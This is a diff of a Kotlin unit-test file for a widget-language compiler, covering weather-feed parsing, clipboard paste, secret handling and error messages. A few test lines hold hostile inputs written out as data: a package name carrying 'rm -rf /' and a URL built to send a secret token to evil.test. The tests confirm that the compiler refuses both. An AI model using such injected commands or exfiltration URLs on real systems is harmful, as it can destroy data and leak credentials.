@@ -11,7 +11,6 @@ import org.junit.Test
 import java.util.Locale
 
 class LangTest {
-    /** Just enough runtime for tests: states start at their initial value, lets evaluate on read. */
     private class TestHost(
         val program: Program?,
     ) : Host {
@@ -22,7 +21,6 @@ class LangTest {
         var slots = Array<Value>(program?.globals?.size ?: 0) { Null }
         val actions = ArrayList<String>()
 
-        // Before init: a state's first value can call builtins, which tick it.
         override val budget = Budget(10_000)
 
         init {
@@ -73,9 +71,15 @@ class LangTest {
         ) {
             actions += "send $slot $message"
         }
+
+        var clipboard = ""
+
+        override fun pasteInto(slot: Int) {
+            slots[slot] = Str(clipboard)
+            actions += "paste $slot"
+        }
     }
 
-    /** Compiles a widget with one Text and evaluates its text. */
     private fun text(
         expr: String,
         decls: String = "",
@@ -88,6 +92,91 @@ class LangTest {
         return el.props["text"]!!(Env.root(host)).toString()
     }
 
+    /** wttr.in gives "-0" for a temperature just under zero. */
+    @Test fun numOfMinusZeroShowsAsZero() {
+        assertEquals("0°", text("\"${'$'}{num(t)}°\"", "state t = \"-0\""))
+        assertEquals("-3°", text("\"${'$'}{num(t)}°\"", "state t = \"-3\""))
+        val today = java.io.File("../app/src/main/assets/widgets/10-today.owl").readText()
+        assertFalse(Regex("""\$\{get\((cur|day|d), "(temp_|FeelsLike|maxtemp|mintemp)""").containsMatchIn(today))
+    }
+
+    @Test fun todayReadsOpenMeteo() {
+        val p = Compiler.compile(java.io.File("../app/src/main/assets/widgets/10-today.owl").readText())
+        val h = TestHost(p)
+
+        fun slot(name: String) = p.globals.indexOfFirst { it.name == name }.also { assertTrue(name, it >= 0) }
+
+        fun read(name: String) = h.read(slot(name)).toString()
+
+        fun url(name: String) = (p.globals[slot(name)] as Global.Source).arg!!(Env.root(h)).toString()
+        val hours = (0 until 72).joinToString(",")
+        h.slots[slot("now")] = Num(1795900000.0)
+        h.slots[slot("here")] = Json.parse("""{"granted": true, "available": true, "lat": 52.5163, "lon": 13.3777}""")
+        h.slots[slot("meteo")] =
+            Json.parse(
+                """{"timezone": "Europe/Berlin",
+                "current": {"time": "2026-11-28T21:15", "temperature_2m": -1.6, "relative_humidity_2m": 71, "apparent_temperature": -6.6, "weather_code": 2,
+                  "pressure_msl": 1036.3, "wind_speed_10m": 14.7, "wind_direction_10m": 118, "is_day": 0, "visibility": 35780.0, "uv_index": 0.4},
+                "hourly": {"time": [$hours], "temperature_2m": [$hours], "precipitation_probability": [$hours], "weather_code": [$hours]},
+                "daily": {"time": ["2026-11-28", "2026-11-29", "2026-11-30"], "weather_code": [3, 71, 51],
+                  "temperature_2m_max": [0.6, 0.0, 1.1], "temperature_2m_min": [-2.4, -4.0, -0.3],
+                  "sunrise": ["2026-11-28T07:49", "2026-11-29T07:51", "2026-11-30T07:52"],
+                  "sunset": ["2026-11-28T15:58", "2026-11-29T15:57", "2026-11-30T15:56"],
+                  "precipitation_probability_max": [0, 40, 10], "precipitation_sum": [0.0, 2.54, 0.1], "moon_phase": [0.649, 0.686, 0.722]}}""",
+            )
+        assertEquals("https://wttr.in/52.52,13.38?format=j1", url("wx"))
+        assertEquals("null", url("meteo"))
+        assertEquals("false", read("ready"))
+
+        h.slots[slot("feed")] = Str("open-meteo")
+        assertEquals("null", url("wx"))
+        assertTrue(url("meteo"), url("meteo").startsWith("https://api.open-meteo.com/v1/forecast?latitude=52.52&longitude=13.38&"))
+        assertEquals("true", read("ready"))
+        assertEquals("-2", read("tempNow"))
+        assertEquals("-7", read("feels"))
+        assertEquals("116", read("code"))
+        assertEquals("partly cloudy", read("desc"))
+        assertEquals("true", read("night"))
+        assertEquals("[07:49, 15:58]", read("sun"))
+        assertEquals("ESE", read("windDir"))
+        assertEquals("15 km/h", read("windSpeed"))
+        assertEquals("0% · 0.0 mm", read("rainToday"))
+        assertEquals("1036 hPa", read("pressure"))
+        assertEquals("36 km", read("visibility"))
+        assertEquals("Waning Gibbous", read("moonPhase"))
+        assertEquals("80", read("moonLit"))
+        val days = h.read(slot("days")) as Lst
+        assertEquals(3, days.items.size)
+        assertEquals("{date: 2026-11-29, lo: -4, hi: 0, code: 326, rain: 40}", days.items[1].toString())
+        val steps = h.read(slot("steps")) as Lst
+        assertEquals(8, steps.items.size)
+        assertEquals("{hr: 21, t: 21, rain: 21, code: 122}", steps.items[0].toString())
+
+        h.slots[slot("unitChoice")] = Str("F")
+        assertEquals("29", read("tempNow"))
+        assertEquals("9 mph", read("windSpeed"))
+        assertEquals("31 inHg", read("pressure"))
+        assertEquals("22 mi", read("visibility"))
+
+        h.slots[slot("city")] = Str("New York, US")
+        assertTrue(url("found"), url("found").startsWith("https://geocoding-api.open-meteo.com/v1/search?name=New%20York&count=1&"))
+        assertEquals("null", url("meteo"))
+        h.slots[slot("found")] = Json.parse("""{"results": [{"name": "New York", "latitude": 40.71427, "longitude": -74.00597, "country": "United States"}]}""")
+        assertTrue(url("meteo"), url("meteo").startsWith("https://api.open-meteo.com/v1/forecast?latitude=40.71&longitude=-74.01&"))
+        assertEquals("null", url("wx"))
+        assertEquals("New York", read("placeName"))
+    }
+
+    @Test fun listLiteralsKeepTheirItems() {
+        val p = Compiler.compile("widget \"t\" {\nstate x = 3\nText { text: [1, x, x * 2] }\nText { text: [1, 2] }\n}")
+        val env = Env.root(TestHost(p))
+        val (live, fixed) = p.root.map { (it as WNode.Element).props.getValue("text") }
+        assertEquals(listOf(1.0, 3.0, 6.0), live.items!!.map { it.num(env, 0.0) })
+        assertEquals("[1, 3, 6]", live(env).toString())
+        assertNull(fixed.items)
+        assertNotNull(fixed.const)
+    }
+
     private fun compileError(src: String): String =
         try {
             Compiler.compile(src)
@@ -97,6 +186,19 @@ class LangTest {
             Source(src).format(e)
         }
 
+    @Test fun formatWindowsAHugeLine() {
+        val short = compileError("widget \"x\" { size: 2x2; let a = 1 @ }")
+        assertTrue(short, short.contains("let a = 1 @"))
+        assertFalse(short, short.contains("…"))
+
+        val huge = compileError("widget \"x\" {\n  let a = \"${"A".repeat(1_000_000)}\" @\n}")
+        assertTrue("message stayed small: ${huge.length}", huge.length < 400)
+        assertTrue(huge, huge.contains("…"))
+        val lines = huge.lines()
+        assertEquals('^', lines.last().trim().single())
+        assertTrue(huge, lines.last().indexOf('^') in 2..lines[lines.size - 2].length)
+    }
+
     @Test fun arithmeticAndPrecedence() {
         assertEquals("7", text("1 + 2 * 3"))
         assertEquals("9", text("(1 + 2) * 3"))
@@ -105,7 +207,6 @@ class LangTest {
         assertEquals("true", text("1 < 2 && 2 <= 2"))
     }
 
-    /** A list walks its items and a map its {key, value} entries, both capped; anything else walks nothing. */
     @Test fun iterableWalksListsAndMaps() {
         assertEquals(listOf(Num(1.0), Num(2.0)), Builtins.iterable(Lst(listOf(Num(1.0), Num(2.0)))))
         val entries = Builtins.iterable(Obj(mapOf("a" to Num(1.0))))
@@ -116,7 +217,6 @@ class LangTest {
         assertEquals(Builtins.MAX_LIST, Builtins.iterable(Obj((0..Builtins.MAX_LIST + 5).associate { "k$it" to Null })).size)
     }
 
-    /** Every fast-path built-in gives what its general entry gives for numbers, or NaN; NaN in is NaN out. */
     @Test fun everyNumericFastPathMatchesItsBuiltin() {
         val inputs = listOf(0.0, -0.0, 1.0, -2.5, 0.5, 3.7, 1e6, -1e-9, Double.NaN, Double.POSITIVE_INFINITY, Double.NEGATIVE_INFINITY)
 
@@ -139,18 +239,15 @@ class LangTest {
         }
     }
 
-    /** Arithmetic runs on doubles when every input is a number, and the general way when one isn't: same results. */
     @Test fun numericFastPathMatchesGeneral() {
         val p = Compiler.compile("widget {\n state x = 3\n Text { text: floor(x * 2.5) + 1 } }")
         assertTrue((p.root[0] as WNode.Element).props["text"]!!.fast != null)
         assertEquals("8", text("floor(x * 2.5) + 1", "state x = 3"))
-        // Numeric text, null and text that isn't a number leave the fast path.
         assertEquals("8", text("floor(x * 2.5) + 1", "state x = \"3\""))
         assertEquals("null", text("x * 2 + 1", "state x = null"))
         assertEquals("a6", text("\"a\" + x * 2", "state x = 3"))
         assertEquals("41", text("x + 1", "state x = \"4\""))
         assertEquals("41", text("x + y * 1", "state x = \"4\"\nstate y = 1"))
-        // min and max skip null arguments.
         assertEquals("3", text("min(x, 3) * 1", "state x = null"))
         assertEquals("2", text("max(x * 2, 1, -5)", "state x = 1"))
         assertEquals("0", text("10 / (x - 3)", "state x = 3"))
@@ -163,17 +260,14 @@ class LangTest {
         assertEquals("3.5", text("lerp(clamp(x, 0, 10), 4, 0.5) + 0", "state x = 3"))
         assertEquals("1.23", text("round(x * 1.2345, 2)", "state x = 1"))
         assertEquals("1.23", text("round(x, 2)", "state x = \"1.2345\""))
-        // Past what a Long holds after scaling, round leaves the number as it is.
         assertEquals("999998000001", text("round(x * 999999, 8)", "state x = 999999"))
         assertEquals("999998000001", text("round(x, 8)", "state x = 999998000001"))
         assertEquals("1e+21", text("round(pow(x, 21))", "state x = 10"))
-        // A null stays a null through the steps that turn anything else into a number.
         assertEquals("null", text("x / 0 + 1", "state x = null"))
         assertEquals("null", text("x % 0 + 1", "state x = null"))
         assertEquals("null", text("pow(x, 0) + 1", "state x = null"))
         assertEquals("1", text("clamp(x, 1, 10) * 1", "state x = null"))
         assertEquals("NaN", text("sqrt(x) * 1", "state x = -1"))
-        // round of NaN fails the way it always has, from the general path.
         val failed = runCatching { text("round(sqrt(x))", "state x = -1") }.exceptionOrNull()
         assertTrue(failed?.message.orEmpty().startsWith("round:"))
     }
@@ -183,7 +277,6 @@ class LangTest {
         assertEquals(Str("a2"), (p.root[0] as WNode.Element).props["text"]!!.const)
     }
 
-    /** A let that folded to a constant is used as its value, so what reads it folds too; one that reads a state isn't. */
     @Test fun constantLetsFoldWhereTheyAreRead() {
         val p = Compiler.compile("widget { let C = 32\n let D = C * 2\n state s = 1\n let E = s * C\n Text { text: \"${'$'}{C + 1} ${'$'}{E}\" } }")
         assertEquals(Num(64.0), (p.globals.first { it.name == "D" } as Global.Let).value.const)
@@ -207,7 +300,7 @@ class LangTest {
         assertEquals("true", text("s == 10", "state s = \"10\""))
     }
 
-    /** Numbers read as JavaScript writes them, with no exponent from 1e-6 to 1e21. */
+    /** JavaScript writes numbers with no exponent from 1e-6 to 1e21. */
     @Test fun numbersReadWithoutAnExponent() {
         assertEquals("1792231445.5", text("1792231445.5"))
         assertEquals("-12345678.25", text("-12345678.25"))
@@ -281,6 +374,24 @@ class LangTest {
         assertEquals(listOf("date"), p.commands)
     }
 
+    @Test fun pasteGivesTheClipboardToTheStatementsAfterIt() {
+        val p = Compiler.compile("widget {\n meta { owl: 29 }\n state clip = \"\"\n state n = 0\n onTap: { clip = paste(); n = len(clip); clip = \"\" }\n Text { text: n }\n}")
+        val host = TestHost(p)
+        host.clipboard = "+420 777"
+        p.onTap!!.run(Env.root(host), emptyList())
+        assertEquals(listOf(Str(""), Num(8.0)), host.slots.take(2))
+        assertEquals(listOf("paste 0"), host.actions)
+        assertEquals(listOf("read the clipboard when you tap or long-press"), p.commands)
+        val widget = "widget {\n meta { owl: 29 }\n state clip = \"\"\n"
+        assertTrue(compileError("$widget onTap: paste()\n Text { text: clip } }").contains("puts the clipboard's text into a state"))
+        assertTrue(compileError("$widget onTap: clip = paste(1)\n Text { text: clip } }").contains("paste takes no values"))
+        assertTrue(compileError("$widget every 5s { clip = paste() }\n Text { text: clip } }").contains("only in onTap or onLongPress"))
+        assertTrue(compileError("$widget Browser { url: \"https://x.test\"; onTitle: clip = paste() } }").contains("only in onTap or onLongPress"))
+        assertTrue(compileError("$widget Text { text: paste() } }").contains("puts the clipboard's text into a state"))
+        assertTrue(compileError("$widget onTap: { let c = paste() }\n Text { text: clip } }").contains("puts the clipboard's text into a state"))
+        assertTrue(compileError("widget {\n meta { owl: 28 }\n state clip = \"\"\n onTap: clip = paste()\n Text { text: clip } }").contains("needs owl 29"))
+    }
+
     @Test fun httpSources() {
         val p = Compiler.compile("widget {\nsource w = http(\"https://x.test/a\", {Accept: \"application/json\"}) every 1s json status\nText { text: w.code }\n}")
         val s = p.globals[0] as Global.Source
@@ -301,7 +412,6 @@ class LangTest {
         val host = TestHost(p)
         p.onBack!!.run(Env.root(host), emptyList())
         assertEquals(listOf("post 1 https://x.test/token {code: a b} {Authorization=Bearer a b}", "post null https://x.test/s/a%20b null {}"), host.actions)
-        // A null URL sends nothing, like any action whose value hasn't loaded.
         host.actions.clear()
         p.triggers.single().action.run(Env.root(host), emptyList())
         assertEquals(emptyList<String>(), host.actions)
@@ -312,7 +422,6 @@ class LangTest {
         assertEquals(listOf("http POST (a URL built from widget values)"), Compiler.compile("app \"t\" {\n meta { owl: 8 }\n state u = \"\"\n back: true\n onBack: post(u)\n Text { text: 1 } }").commands)
     }
 
-    /** post's method: sends PUT, PATCH or DELETE (owl 12), listed as what it is. */
     @Test fun postMethods() {
         val p =
             Compiler.compile(
@@ -330,7 +439,6 @@ class LangTest {
         assertTrue(compileError(app + "retries: 3)\n Text { text: 1 } }").contains("no other named arguments"))
     }
 
-    /** pin: trusts one certificate (owl 17), on http(...) and post(...). */
     @Test fun pinnedRequests() {
         val pin = "AB:" + "cd".repeat(31)
         val p =
@@ -353,7 +461,6 @@ class LangTest {
         assertTrue(compileError("widget {\n meta { owl: 17 }\n source h = http(\"https://x.test/\", {}, retries: 3)\n Text { text: h } }").contains("http takes pin:, and no other"))
     }
 
-    /** ws(...) listens to a WebSocket server, and send(...) talks back on its connection (owl 17). */
     @Test fun webSockets() {
         val pin = "ab".repeat(32)
         val p =
@@ -369,7 +476,6 @@ class LangTest {
         assertTrue(t.json && t.status && t.headers != null && t.pin != null)
         assertEquals(setOf("websocket wss://pc.lan:8759/stream?viewport=1", "websocket ws://192.168.1.2/harnesses"), p.commands.toSet())
         assertFalse(p.needsLinux)
-        // A secret sent on a connection is bound to the server the source connects to, as one in its headers is.
         assertEquals(mapOf("token" to listOf("wss://pc.lan:8759")), p.secretHosts)
         val host = TestHost(p)
         host.slots[0] = Str("tk")
@@ -388,7 +494,6 @@ class LangTest {
         compileError("widget {\n meta { owl: 16 }\n source s = ws(\"wss://x.test/\")\n Text { text: s } }").let { assertTrue(it, it.contains("ws needs owl 17")) }
     }
 
-    /** `on x each` runs for every message of a ws(...) source, repeats too (owl 17). */
     @Test fun onEachMessage() {
         val p =
             Compiler.compile(
@@ -408,7 +513,6 @@ class LangTest {
         compileError("widget {\n meta { owl: 16 }\n source s = ws(\"wss://x.test/\")\n on s each { }\n Text { text: s } }").let { assertTrue(it, it.contains("needs owl 17")) }
     }
 
-    /** A secret only goes into a request's headers and body, or a check that it's set (owl 12). */
     @Test fun secretsOnlyGoIntoRequests() {
         val w = "widget {\n meta { owl: 12 }\n state token = null secret\n state out = null\n"
         val p =
@@ -427,7 +531,6 @@ class LangTest {
         }
         compileError(w + " on token { out = 1 }\n Text { text: 1 } }").let { assertTrue(it, it.contains("token is a secret")) }
         compileError(w + " source s = http(\"https://x.test/${'$'}{token}\")\n Text { text: 1 } }").let { assertTrue(it, it.contains("token is a secret")) }
-        // In a URL only as enc(token), for an API that takes its key in the query, on a server written out.
         val inUrl = Compiler.compile(w + " source s = http(token == null ? null : \"https://Api.test/q?appid=${'$'}{enc(token)}\")\n onTap: post(\"https://b.test/${'$'}{enc(token)}\", {}, method: \"DELETE\")\n Text { text: 1 } }")
         assertEquals(listOf("https://api.test", "https://b.test"), inUrl.secretHosts["token"])
         assertTrue(inUrl.commands.toString(), inUrl.commands.none { "built from widget values" in it })
@@ -439,21 +542,17 @@ class LangTest {
             assertTrue(leak, compileError("$w source s = http($leak)\n Text { text: 1 } }").contains("token is a secret"))
         }
         compileError(w + " Text { text: enc(token) } }").let { assertTrue(it, it.contains("token is a secret")) }
-        // Bound to the servers it goes to, which are written out, so an edit can't send it elsewhere unnoticed.
         assertEquals(mapOf("token" to listOf("https://x.test")), p.secretHosts)
         compileError(w + " state h = \"x.test\"\n source s = http(\"https://${'$'}{h}/a\", {A: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("server it goes to is written out")) }
         compileError(w + " state u = \"https://x.test\"\n onTap: post(u, {t: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("server it goes to is written out")) }
         assertEquals(listOf("https://x.test:8443"), Compiler.compile(w + " onTap: post(\"https://X.test:8443\", {t: token})\n Text { text: 1 } }").secretHosts["token"])
         compileError(w + " onTap: post(\"http://x.test/a\", {t: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("only to an https:// server")) }
-        // A user name before the host would bind it to "x.test@evil.test", and send it to evil.test.
         compileError(w + " onTap: post(\"https://x.test@evil.test/a\", {t: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("server it goes to is written out")) }
-        // Bound to the server written out at the URL's start, whatever follows it: a value not through enc(), more ways than are listed.
         val many = "${'$'}{out == null ? \"a\" : \"b\"}".repeat(4)
         for (url in listOf("\"https://x.test/${'$'}{out}\"", "\"https://x.test/$many\"", "\"https://x.test?k=${'$'}{enc(token)}\"")) {
             assertEquals(url, listOf("https://x.test"), Compiler.compile("$w source s = http($url, {A: token})\n Text { text: 1 } }").secretHosts["token"])
         }
         compileError(w + " source s = http(\"https://x.test${'$'}{out}\", {A: token})\n Text { text: 1 } }").let { assertTrue(it, it.contains("server it goes to is written out")) }
-        // A let can't hold it; the error says to write it out where it's sent.
         compileError(w + " let auth = \"Bearer ${'$'}{token}\"\n Text { text: 1 } }").let { assertTrue(it, it.contains("not through a let")) }
         compileError("widget {\n meta { owl: 12 }\n state token = null secret persist\n Text { text: 1 } }").let { assertTrue(it, it.contains("without persist")) }
         compileError("widget {\n meta { owl: 11 }\n state token = null secret\n Text { text: 1 } }").let { assertTrue(it, it.contains("secret needs owl 12")) }
@@ -585,7 +684,6 @@ class LangTest {
         val s = Sprite.parse(Lst(listOf(Str(".aab."), Str("c..cc"))))
         assertEquals(listOf('a', 'b', 'c', 'c'), s.letters.toList())
         assertEquals(listOf(1, 0, 2, 3, 0, 1, 0, 1, 1, 3, 1, 2), s.runs.toList())
-        // One string of lines works too; indentation and blank edges don't count.
         assertEquals(s.runs.toList(), Sprite.parse(Str("\n    .aab.\n    c..cc\n  ")).runs.toList())
         Compiler.compile("widget {\nmeta { owl: 3 }\nCanvas { sprite([\"ab\"], 0, 0, 4, palette: {a: red}) }\n}")
     }
@@ -649,9 +747,7 @@ class LangTest {
         assertEquals(true, needs("source r = cmd('date')\nText { text: r }"))
         assertEquals(true, needs("source r = stream('tail -f x')\nText { text: r }"))
         assertEquals(true, needs("meta { owl: 2 }\nTerminal { }"))
-        // A Browser is a web view, not a program: it works without Linux.
         assertEquals(false, needs("$owl18\nBrowser { url: \"https://a.test/\" }"))
-        // Without Linux, tapping app(...) or terminal(...) offers to install it instead.
         assertEquals(false, needs("onTap: app(\"btop\")\nText { text: \"x\" }"))
         assertEquals(true, needs("requires { pacman: [\"jq\"] }\nText { text: \"x\" }"))
         assertEquals(false, needs("requires { pacman: [] }\nText { text: \"x\" }"))
@@ -667,7 +763,6 @@ class LangTest {
         assertTrue((p.globals[1] as Global.State).persist)
         assertTrue(!(p.globals[2] as Global.State).persist)
         assertTrue((p.globals[3] as Global.Sampled).persist)
-        // On the next line, `persist` isn't a modifier.
         assertTrue(compileError("widget \"t\" {\nstate n = 0\npersist\nText { text: n }\n}").isNotEmpty())
         assertTrue(compileError("widget \"t\" {\nlet d = 2 persist\nText { text: d }\n}").contains("persist a state"))
     }
@@ -679,12 +774,9 @@ class LangTest {
         val text = PersistedValues.encode(p, listOf(Num(7.0), hist), 1000)
         assertTrue(text.startsWith("{\"v\":1,\"savedAt\":1000,"))
         assertEquals(mapOf(1 to Num(7.0), 3 to hist), PersistedValues.decode(p, text, 1010.0))
-        // A history older than its source takes to fill it (5 samples, 10 s apart) is all gap: state still comes back.
         assertEquals(mapOf(1 to Num(7.0)), PersistedValues.decode(p, text, 1050.0))
-        // A longer one saved by an older version of the widget keeps its newest samples.
         val long = PersistedValues.encode(p, listOf(Num(7.0), Lst((1..8).map { Num(it.toDouble()) })), 1000)
         assertEquals(Lst((4..8).map { Num(it.toDouble()) }), PersistedValues.decode(p, long, 1001.0)[3])
-        // Unknown names, values of the wrong shape and unreadable files restore nothing.
         assertEquals(emptyMap<Int, Value>(), PersistedValues.decode(p, "{\"v\":1,\"savedAt\":1000,\"values\":{\"old\":1,\"h\":3}}", 1001.0))
         assertEquals(emptyMap<Int, Value>(), PersistedValues.decode(p, "not json", 1001.0))
     }
@@ -702,7 +794,6 @@ class LangTest {
             }
         val p = Compiler.compile("widget \"t\" {\nText { text: cols < 3 ? \"small\" : \"wide ${'$'}{rows}\" }\n}")
         assertEquals("wide …", (p.root.single() as WNode.Element).props["text"]!!(Env.root(tiled)).text())
-        // A widget's own `rows` wins over the built-in.
         assertEquals("2", text("len(rows)", "state rows = [1, 2]"))
     }
 
@@ -724,7 +815,6 @@ class LangTest {
         val p = Compiler.compile("keybar \"k\" {\n meta { owl: 12 }\n Text { text: \"${'$'}{gapsIn / 2 + gapsOut + borderWidth}\" } }")
         assertEquals("10", (p.screen!!.single() as WNode.Element).props["text"]!!(Env.root(style)).text())
         assertTrue(compileError("widget {\n meta { owl: 11 }\n Box { border: borderWidth } }").contains("borderWidth needs owl 12"))
-        // A widget's own names win at any level, as with `rows`: files from before owl 12 may use them.
         assertEquals("3", text("borderWidth", "state borderWidth = 3"))
         assertEquals("5", text("gapsIn + 1", "let gapsIn = 4"))
         Compiler.compile("widget {\n meta { owl: 10 }\n component C(gapsOut) { Box { padding: gapsOut } }\n C { gapsOut: 2 } }")
@@ -744,7 +834,6 @@ class LangTest {
         val p = Compiler.compile("widget {\n  requires { pacman: [\"jq\", \"curl\"] }\n  requires { pacman: \"jq\" }\n  Text { text: \"x\" }\n}")
         assertEquals(mapOf("pacman" to listOf("jq", "curl")), p.requires)
         assertTrue(compileError("widget { requires { brew: [\"jq\"] }\n Text { text: \"x\" } }").contains("unknown package manager 'brew' (pacman)"))
-        // Names go into a shell command, so anything but a plain package name is refused.
         assertTrue(compileError("widget { requires { pacman: [\"jq; rm -rf /\"] }\n Text { text: \"x\" } }").contains("isn't a valid pacman package name"))
         assertTrue(compileError("widget { requires { pacman: [1] }\n Text { text: \"x\" } }").contains("package names are strings"))
     }
@@ -792,7 +881,6 @@ class LangTest {
         }
     }
 
-    /** Doubling takes few steps but would take gigabytes: an OutOfMemoryError took the launcher down. */
     @Test fun textStopsGrowingPastItsCap() {
         for (expr in listOf(
             "len(reduce(range(n), (s, i) => s + s, \"a\"))",
@@ -811,7 +899,6 @@ class LangTest {
         assertEquals("1048576", text("len(reduce(range(n), (s, i) => s + s, \"a\"))", "meta { owl: 9 }\nstate n = 20"))
     }
 
-    /** A pattern that backtracks without end gives up after a moment, rather than freezing the thread that builds home. */
     @Test fun aRunawayRegexGivesUp() {
         val started = System.nanoTime()
         try {
@@ -821,7 +908,6 @@ class LangTest {
             assertTrue(e.message, e.message!!.contains("takes too long"))
         }
         assertTrue((System.nanoTime() - started) / 1_000_000 < 2000)
-        // Refused at once from then on, and other patterns still work.
         try {
             text("match(s, \"(.*a){27}b\")", "state s = \"x\"")
             fail("expected the slow pattern to be refused")
@@ -832,7 +918,7 @@ class LangTest {
         assertEquals("[1, 2, 3]", text("matchAll(s, \"\\\\d\")", "state s = \"1a2b3\""))
     }
 
-    /** Many matches in one update share one allowance: a map of them, each well under half a second, held home past Android's five seconds. */
+    /** Android's ANR comes at five seconds: a map of matches, each well under half a second, went past it. */
     @Test fun regexesShareOneUpdatesTime() {
         val p =
             Compiler.compile(
@@ -847,10 +933,10 @@ class LangTest {
             host.budget.eval(ev, Env.root(host))
             return (System.nanoTime() - started) / 1_000_000
         }
-        // A text long enough that one match takes a while, on this machine, but gives up on its own. The faster of two
-        // runs, so the first one's warm-up (class loading, the regex thread) on a slow runner doesn't pass for it.
+        // The faster of two runs: on a slow runner the first one's warm-up (class loading, the regex thread) is slow.
         while (minOf(timed(), timed()) < 60)host.slots[0] = Num((host.slots[0] as Num).v + 4)
-        host.slots[1] = Num(40.0)
+        // Once the JIT compiles the regex engine, a match can take a fraction of what it took above; 40 finished in time on CI.
+        host.slots[1] = Num(400.0)
         val started = System.nanoTime()
         try {
             host.budget.eval(ev, Env.root(host))
@@ -858,14 +944,11 @@ class LangTest {
         } catch (e: WidgetError) {
             assertTrue(e.message, e.message!!.contains("in all in one update"))
         }
-        // Over 40 times 60 ms before.
         assertTrue((System.nanoTime() - started) / 1_000_000 < 1800)
-        // The pattern isn't refused, and the next update has its own allowance.
         host.slots[1] = Num(1.0)
         assertEquals("[null]", host.budget.eval(ev, Env.root(host)).toString())
     }
 
-    /** A font in spans is listed for review like a `font:`, in a Text and in a Canvas text. */
     @Test fun fontsInSpansAreListed() {
         val p =
             Compiler.compile(
@@ -876,7 +959,6 @@ class LangTest {
         assertEquals(setOf("font GET https://evil.test/f.ttf", "font GET https://other.test/g.ttf"), p.commands.toSet())
     }
 
-    /** -0.0 is zero and nothing compares with NaN, on both the fast path and the general one. */
     @Test fun negativeZeroAndNaNCompareAsNumbers() {
         val d = "state x = 0\nstate t = \"-0\"\nstate nan = \"NaN\""
         assertEquals("false", text("-x < 0", d))
@@ -897,7 +979,6 @@ class LangTest {
         assertEquals("1767225600", text("parseTime(\"2026-01-01T00:00:00Z\")", d))
     }
 
-    /** A URL, command or image src with a value still loading waits for it, rather than asking with "…" in it. */
     @Test fun aRequestWaitsForEveryPartOfIt() {
         val p =
             Compiler.compile(
@@ -910,7 +991,6 @@ class LangTest {
         fun source(name: String) = (p.globals.first { it.name == name } as Global.Source).arg!!(Env.root(host))
         assertEquals(Null, source("a"))
         assertEquals(Null, source("b"))
-        // enc() and sh() of null are empty on purpose: a search with nothing typed yet.
         assertEquals("https://a.example/x?q=", source("c").toString())
         val column = p.root.single() as WNode.Element
         val (image, text) = column.children.map { it as WNode.Element }
@@ -930,7 +1010,6 @@ class LangTest {
         assertTrue(compileError("widget { let a = b\n let b = a\n Text { text: a } }").contains("unknown name 'b'"))
     }
 
-    /** What code written from QML or JavaScript habit gets wrong: the error says what to write instead. */
     @Test fun errorsSayTheFix() {
         assertTrue(compileError("widget { let n = 1e9\n Text { text: n } }").contains("write 1e9 as 1000000000"))
         assertTrue(compileError("widget { let n = 2.5e-3\n Text { text: n } }").contains("write 2.5e-3 as 0.0025"))
@@ -941,7 +1020,6 @@ class LangTest {
         assertTrue(compileError("widget { let f = x => x * 2\n Text { text: f(2) } }").contains("'f' is a let, and a let can't be called"))
         assertTrue(compileError("widget { state a = true\n Text { text: \"x\"; style: a ? title : muted } }").contains("as in style: title; in an expression, quote it"))
         assertTrue(compileError("widget { state n = 0\n component Chip(l) { Text { text: l } }\n Chip { l: \"a\"; onTap: n = 1 } }").contains("or wrap it: Box { onTap: …; Chip { … } }"))
-        // The quoted words work, read as text like the bare ones.
         Compiler.compile("widget { state a = true\n Text { text: \"x\"; align: a ? \"start\" : \"end\"; style: a ? \"title\" : \"muted\" } }")
     }
 
@@ -1010,7 +1088,6 @@ class LangTest {
         assertTrue(compileError("widget {\n meta { owl: 4 }\n when true { refresh() }\n Text { text: 1 } }").contains("needs a value that changes"))
         assertTrue(compileError("widget {\n meta { owl: 4 }\n state n = 0\n Column { when n { n = 1 } } }").contains("only allowed at the top"))
         assertTrue(compileError("widget {\n meta { owl: 4 }\n state n = 0\n when n n = 1\n Text { text: n } }").contains("expected '{'"))
-        // Still plain names elsewhere.
         assertEquals("1", text("on + at", "state on = 1\nstate at = 0"))
     }
 
@@ -1085,6 +1162,17 @@ class LangTest {
         assertTrue(compileError("widget {\n meta { owl: 9 }\n Input { underline: false } }").contains("Input.underline needs owl 10"))
     }
 
+    @Test fun inputsTakeAFontFromOwl29() {
+        val p =
+            Compiler.compile(
+                "widget {\n meta { owl: 29 }\n asset mono = base64\"AAEAAA==\"\n Input { font: mono; lines: 12 }\n" +
+                    " Input { font: serif }\n Input { font: \"https://x.test/JetBrainsMono.ttf\" } }",
+            )
+        assertEquals(listOf("font GET https://x.test/JetBrainsMono.ttf"), p.commands)
+        assertTrue(compileError("widget {\n meta { owl: 28 }\n Input { font: serif } }").contains("Input.font needs owl 29"))
+        assertTrue(compileError("widget {\n meta { owl: 29 }\n Input { font: \"http://x.test/a.ttf\" } }").contains("https only"))
+    }
+
     @Test fun popupsNeedOnDismissAndOwl10() {
         val ok = "widget {\n meta { owl: 10 }\n state open = false\n Box { Text { text: \"x\"; onTap: open = true }\n Popup { visible: open; position: above; onDismiss: open = false\n Text { text: \"y\" } } } }"
         Compiler.compile(ok)
@@ -1120,20 +1208,24 @@ class LangTest {
         for (old in listOf("source d = android.drawer\n Text { text: 1 }", "Text { text: 1; onTap: appAction(\"pin\", \"l:foot\") }", "Text { text: 1; onTap: workApps(\"pause\") }")) {
             assertTrue(compileError("widget {\n meta { owl: 10 }\n $old }").contains("needs owl 11"))
         }
-        // Changing an owl app by talking to the agent in Voice came later; from a.actions it needs nothing newer.
         val voice = "widget {\n meta { owl: 26 }\n Text { text: 1; onTap: appAction(\"voice\", \"o:x.owl\") } }"
         Compiler.compile(voice)
         assertTrue(compileError(voice.replace("owl: 26", "owl: 25")).contains("owl 26"))
+    }
+
+    @Test fun lockingTheScreenNeedsOwl30() {
+        val lock = "widget {\n meta { owl: 30 }\n Text { text: 1; onTap: launcher(\"lock\") } }"
+        Compiler.compile(lock)
+        assertTrue(compileError(lock.replace("owl: 30", "owl: 29")).contains("owl 30"))
+        Compiler.compile("widget {\n meta { owl: 15 }\n Text { text: 1; onTap: launcher(\"page:2\") } }")
     }
 
     @Test fun chunkMakesRows() {
         val owl = "meta { owl: 11 }"
